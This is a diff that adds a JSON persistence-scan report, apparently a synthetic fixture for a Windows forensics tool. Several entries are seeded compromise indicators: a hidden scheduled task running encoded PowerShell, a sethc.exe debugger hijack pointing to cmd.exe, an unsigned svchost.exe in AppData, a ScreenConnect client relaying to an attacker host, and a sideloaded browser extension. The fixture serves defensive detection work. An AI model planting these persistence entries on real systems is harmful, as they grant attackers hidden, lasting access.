@@ -1,0 +1,420 @@
+{
+ "Kind": "traceCORE persistence",
+ "Version": 1,
+ "Computer": "WORKSTATION-01",
+ "CollectedUtc": "2026-11-25 18:49:10",
+ "Status": {
+  "run": {
+   "Status": "Collected",
+   "Count": 3,
+   "Detail": ""
+  },
+  "svc": {
+   "Status": "Collected",
+   "Count": 3,
+   "Detail": ""
+  },
+  "task": {
+   "Status": "Collected",
+   "Count": 2,
+   "Detail": ""
+  },
+  "startup": {
+   "Status": "Collected",
+   "Count": 1,
+   "Detail": ""
+  },
+  "wmi": {
+   "Status": "Collected",
+   "Count": 0,
+   "Detail": ""
+  },
+  "winlogon": {
+   "Status": "Collected",
+   "Count": 2,
+   "Detail": ""
+  },
+  "ifeo": {
+   "Status": "Collected",
+   "Count": 1,
+   "Detail": ""
+  },
+  "com": {
+   "Status": "Collected",
+   "Count": 0,
+   "Detail": ""
+  },
+  "ext": {
+   "Status": "Collected",
+   "Count": 2,
+   "Detail": ""
+  },
+  "office": {
+   "Status": "Collected",
+   "Count": 0,
+   "Detail": ""
+  },
+  "lsa": {
+   "Status": "Collected",
+   "Count": 2,
+   "Detail": ""
+  },
+  "bits": {
+   "Status": "Failed",
+   "Count": 0,
+   "Detail": "Access is denied (BITS jobs of other users need administrator rights)"
+  }
+ },
+ "Items": [
+  {
+   "Cat": "run",
+   "Name": "OneDriveUpdate",
+   "Where": "HKU\\S-1-5-21-1000\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+   "Cmd": "C:\\Users\\user1\\AppData\\Roaming\\Microsoft\\updater\\svchost.exe",
+   "User": "WORKSTATION-01\\user1",
+   "Target": "C:\\Users\\user1\\AppData\\Roaming\\Microsoft\\updater\\svchost.exe",
+   "Exists": true,
+   "Signer": "",
+   "SignStatus": "NotSigned",
+   "Sha256": "3c9a1d0000000000000000000000000000000000000000000000000000000004",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "2026-11-02 21:15:44",
+   "Basis": "Program file created",
+   "Extra": null
+  },
+  {
+   "Cat": "run",
+   "Name": "SecurityHealth",
+   "Where": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+   "Cmd": "%windir%\\system32\\SecurityHealthSystray.exe",
+   "User": "",
+   "Target": "C:\\Windows\\system32\\SecurityHealthSystray.exe",
+   "Exists": true,
+   "Signer": "Microsoft Windows",
+   "SignStatus": "Valid",
+   "Sha256": "aa1100000000000000000000000000000000000000000000000000000000aa11",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "2025-01-10 14:00:00",
+   "Basis": "Program file created",
+   "Extra": null
+  },
+  {
+   "Cat": "run",
+   "Name": "Adobe Acrobat Update",
+   "Where": "HKLM\\SOFTWARE\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\Run",
+   "Cmd": "\"C:\\Program Files (x86)\\Common Files\\Adobe\\ARM\\1.0\\AdobeARM.exe\"",
+   "User": "",
+   "Target": "C:\\Program Files (x86)\\Common Files\\Adobe\\ARM\\1.0\\AdobeARM.exe",
+   "Exists": true,
+   "Signer": "Adobe Inc.",
+   "SignStatus": "Valid",
+   "Sha256": "bb2200000000000000000000000000000000000000000000000000000000bb22",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "2025-06-02 12:14:00",
+   "Basis": "Program file created",
+   "Extra": null
+  },
+  {
+   "Cat": "task",
+   "Name": "\\Microsoft\\Windows\\Maintenance\\SysCheck",
+   "Where": "C:\\Windows\\System32\\Tasks\\Microsoft\\Windows\\Maintenance\\SysCheck",
+   "Cmd": "\"powershell.exe\" -nop -w hidden -enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAA=",
+   "User": "WORKSTATION-01\\user1",
+   "Target": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "Exists": true,
+   "Signer": "Microsoft Windows",
+   "SignStatus": "Valid",
+   "Sha256": "cc3300000000000000000000000000000000000000000000000000000000cc33",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "2026-11-03 14:52:10",
+   "Basis": "Task registration date",
+   "Extra": {
+    "State": "Ready",
+    "Author": "WORKSTATION-01\\user1",
+    "Triggers": "Logon, Time",
+    "Hidden": true
+   }
+  },
+  {
+   "Cat": "task",
+   "Name": "\\Microsoft\\Windows\\Defrag\\ScheduledDefrag",
+   "Where": "C:\\Windows\\System32\\Tasks\\Microsoft\\Windows\\Defrag\\ScheduledDefrag",
+   "Cmd": "\"%windir%\\system32\\defrag.exe\" -c -h -o -$",
+   "User": "SYSTEM",
+   "Target": "C:\\Windows\\system32\\defrag.exe",
+   "Exists": true,
+   "Signer": "Microsoft Windows",
+   "SignStatus": "Valid",
+   "Sha256": "dd4400000000000000000000000000000000000000000000000000000000dd44",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "2025-01-10 14:00:00",
+   "Basis": "Task registration date",
+   "Extra": {
+    "State": "Ready",
+    "Author": "Microsoft Corporation",
+    "Triggers": "",
+    "Hidden": false
+   }
+  },
+  {
+   "Cat": "ifeo",
+   "Name": "sethc.exe -> Debugger",
+   "Where": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\sethc.exe",
+   "Cmd": "C:\\Windows\\System32\\cmd.exe",
+   "User": "",
+   "Target": "C:\\Windows\\System32\\cmd.exe",
+   "Exists": true,
+   "Signer": "Microsoft Windows",
+   "SignStatus": "Valid",
+   "Sha256": "ee5500000000000000000000000000000000000000000000000000000000ee55",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "2026-11-03 15:01:37",
+   "Basis": "Value seen in this trace",
+   "Extra": {
+    "Image": "sethc.exe"
+   }
+  },
+  {
+   "Cat": "svc",
+   "Name": "ScreenConnect Client (9b17aa00bb110c44)",
+   "Where": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\ScreenConnect Client (9b17aa00bb110c44)",
+   "Cmd": "\"C:\\Program Files (x86)\\ScreenConnect Client (9b17aa00bb110c44)\\ScreenConnect.ClientService.exe\" \"?e=Access&y=Guest&h=attacker-relay.screenconnect.com&p=443\"",
+   "User": "LocalSystem",
+   "Target": "C:\\Program Files (x86)\\ScreenConnect Client (9b17aa00bb110c44)\\ScreenConnect.ClientService.exe",
+   "Exists": true,
+   "Signer": "ConnectWise, LLC",
+   "SignStatus": "Valid",
+   "Sha256": "8f210000000000000000000000000000000000000000000000000000000077aa",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "2026-11-02 21:12:58",
+   "Basis": "Program file created",
+   "Extra": {
+    "Service": "ScreenConnect Client (9b17aa00bb110c44)",
+    "StartMode": "Auto",
+    "State": "Running"
+   }
+  },
+  {
+   "Cat": "svc",
+   "Name": "ScreenConnect Client (5f2c0a1b9e8d7c6b)",
+   "Where": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\ScreenConnect Client (5f2c0a1b9e8d7c6b)",
+   "Cmd": "\"C:\\Program Files (x86)\\ScreenConnect Client (5f2c0a1b9e8d7c6b)\\ScreenConnect.ClientService.exe\" \"?e=Access&y=Guest&h=instance-example-relay.screenconnect.com&p=443\"",
+   "User": "LocalSystem",
+   "Target": "C:\\Program Files (x86)\\ScreenConnect Client (5f2c0a1b9e8d7c6b)\\ScreenConnect.ClientService.exe",
+   "Exists": true,
+   "Signer": "ConnectWise, LLC",
+   "SignStatus": "Valid",
+   "Sha256": "8f210000000000000000000000000000000000000000000000000000000077aa",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "2024-03-14 14:02:00",
+   "Basis": "Program file created",
+   "Extra": {
+    "Service": "ScreenConnect Client (5f2c0a1b9e8d7c6b)",
+    "StartMode": "Auto",
+    "State": "Running"
+   }
+  },
+  {
+   "Cat": "svc",
+   "Name": "Print Spooler",
+   "Where": "HKLM\\SYSTEM\\CurrentControlSet\\Services\\Spooler",
+   "Cmd": "C:\\Windows\\System32\\spoolsv.exe",
+   "User": "LocalSystem",
+   "Target": "C:\\Windows\\System32\\spoolsv.exe",
+   "Exists": true,
+   "Signer": "Microsoft Windows",
+   "SignStatus": "Valid",
+   "Sha256": "ff6600000000000000000000000000000000000000000000000000000000ff66",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "2025-01-10 14:00:00",
+   "Basis": "Program file created",
+   "Extra": {
+    "Service": "Spooler",
+    "StartMode": "Auto",
+    "State": "Running"
+   }
+  },
+  {
+   "Cat": "startup",
+   "Name": "Microsoft Teams.lnk",
+   "Where": "C:\\Users\\user1\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup",
+   "Cmd": "\"C:\\Users\\user1\\AppData\\Local\\Microsoft\\WindowsApps\\ms-teams.exe\" msteams:system-initiated",
+   "User": "user1",
+   "Target": "C:\\Users\\user1\\AppData\\Local\\Microsoft\\WindowsApps\\ms-teams.exe",
+   "Exists": true,
+   "Signer": "Microsoft Corporation",
+   "SignStatus": "Valid",
+   "Sha256": "",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "2025-02-03 16:20:00",
+   "Basis": "Startup entry created",
+   "Extra": null
+  },
+  {
+   "Cat": "ext",
+   "Name": "PDF Helper (Chrome)",
+   "Where": "C:\\Users\\user1\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Extensions\\jhdkqpexampleid",
+   "Cmd": "Extension jhdkqpexampleid",
+   "User": "user1",
+   "Target": "",
+   "Exists": true,
+   "Signer": "",
+   "SignStatus": "",
+   "Sha256": "",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "2026-11-02 21:30:05",
+   "Basis": "Extension installed",
+   "Extra": {
+    "Browser": "Chrome",
+    "Id": "jhdkqpexampleid",
+    "Version": "1.0.2",
+    "FromWebStore": false,
+    "Location": 4,
+    "Permissions": "<all_urls>, tabs, webRequest",
+    "Profile": "Default",
+    "PrefsFile": "Secure Preferences"
+   }
+  },
+  {
+   "Cat": "ext",
+   "Name": "Adobe Acrobat (Edge)",
+   "Where": "C:\\Users\\user1\\AppData\\Local\\Microsoft\\Edge\\User Data\\Default\\Extensions\\elhekieexampleid",
+   "Cmd": "Extension elhekieexampleid",
+   "User": "user1",
+   "Target": "",
+   "Exists": true,
+   "Signer": "",
+   "SignStatus": "",
+   "Sha256": "",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "2025-06-02 12:30:00",
+   "Basis": "Extension installed",
+   "Extra": {
+    "Browser": "Edge",
+    "Id": "elhekieexampleid",
+    "Version": "24.1",
+    "FromWebStore": true,
+    "Location": 1,
+    "Permissions": "contextMenus, tabs",
+    "Profile": "Default",
+    "PrefsFile": "Secure Preferences"
+   }
+  },
+  {
+   "Cat": "winlogon",
+   "Name": "Userinit",
+   "Where": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon",
+   "Cmd": "C:\\Windows\\system32\\userinit.exe,",
+   "User": "",
+   "Target": "C:\\Windows\\system32\\userinit.exe",
+   "Exists": true,
+   "Signer": "Microsoft Windows",
+   "SignStatus": "Valid",
+   "Sha256": "",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "2025-01-10 14:00:00",
+   "Basis": "Program file created",
+   "Extra": null
+  },
+  {
+   "Cat": "winlogon",
+   "Name": "Shell",
+   "Where": "HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon",
+   "Cmd": "explorer.exe",
+   "User": "",
+   "Target": "C:\\Windows\\explorer.exe",
+   "Exists": true,
+   "Signer": "Microsoft Windows",
+   "SignStatus": "Valid",
+   "Sha256": "",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "2025-01-10 14:00:00",
+   "Basis": "Program file created",
+   "Extra": null
+  },
+  {
+   "Cat": "lsa",
+   "Name": "Security Packages: kerberos",
+   "Where": "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa",
+   "Cmd": "kerberos",
+   "User": "",
+   "Target": "kerberos",
+   "Exists": false,
+   "Signer": "",
+   "SignStatus": "",
+   "Sha256": "",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "",
+   "Basis": "",
+   "Extra": {
+    "Kind": "LSA"
+   }
+  },
+  {
+   "Cat": "lsa",
+   "Name": "Print monitor: Local Port",
+   "Where": "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Print\\Monitors\\Local Port",
+   "Cmd": "localspl.dll",
+   "User": "",
+   "Target": "C:\\Windows\\system32\\localspl.dll",
+   "Exists": true,
+   "Signer": "Microsoft Windows",
+   "SignStatus": "Valid",
+   "Sha256": "",
+   "ArgFile": "",
+   "ArgSigner": "",
+   "ArgSignStatus": "",
+   "ArgSha256": "",
+   "FirstSeenUtc": "",
+   "Basis": "",
+   "Extra": {
+    "Kind": "PrintMonitor"
+   }
+  }
+ ]
+}
